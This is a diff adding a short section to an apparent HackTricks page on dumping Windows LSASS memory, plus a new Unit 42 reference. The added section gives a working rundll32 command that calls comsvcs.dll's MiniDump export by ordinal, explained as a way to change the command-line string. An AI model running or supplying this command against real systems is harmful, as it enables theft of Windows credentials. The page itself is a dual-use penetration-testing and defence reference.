@@ -96,6 +96,12 @@ rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump <lsass pid> lsass.dmp full
 
 **You can automate this process with** [**lssasy**](https://github.com/Hackndo/lsassy).
 
+**Ordinal-based invocation:** `rundll32.exe` can call the same dump export by ordinal instead of spelling out `MiniDump`. The reported command located the LSASS PID with `tasklist`/`find` and invoked ordinal `#+000024`; this changes the command-line string, not the required access to LSASS or the dump operation. The dump file need not have a `.dmp` extension.<sup>[[19]](#references)</sup>
+
+```cmd
+rundll32.exe C:\Windows\System32\comsvcs.dll,#+000024 <lsass_pid> C:\Windows\Temp\lsass.dmp full
+```
+
 ### **Dumping lsass with Task Manager**
 
 1. Right click on the Task Bar and click on Task Manager
@@ -562,6 +568,8 @@ This means **hardware binding prevents off-device export but not same-user use o
 
 
 
+
+
 ## References
 
 - [1] [Unit 42 – An Investigation Into Years of Undetected Operations Targeting High-Value Sectors](https://unit42.paloaltonetworks.com/cl-unk-1068-targets-critical-sectors/)
@@ -582,4 +590,5 @@ This means **hardware binding prevents off-device export but not same-user use o
 - [16] [S12 DumpNTDS.cpp](https://github.com/S12cybersecurity/HandleRedirect/blob/main/DumpNTDS/DumpNTDS/DumpNTDS.cpp)
 - [17] [VMkatz - supported inputs and quick start](https://github.com/nikaiw/VMkatz)
 - [18] [0xdf - HTB: Checkpoint](https://0xdf.gitlab.io/2026/10/24/htb-checkpoint.html)
+- [19] [Unit 42 – QUIC and Covert: Novel HTTP/3-Powered RATs Target Southeast Asian Governments](https://unit42.paloaltonetworks.com/custom-rats-target-southeast-asia-governments)
 {{#include ../../banners/hacktricks-training.md}}
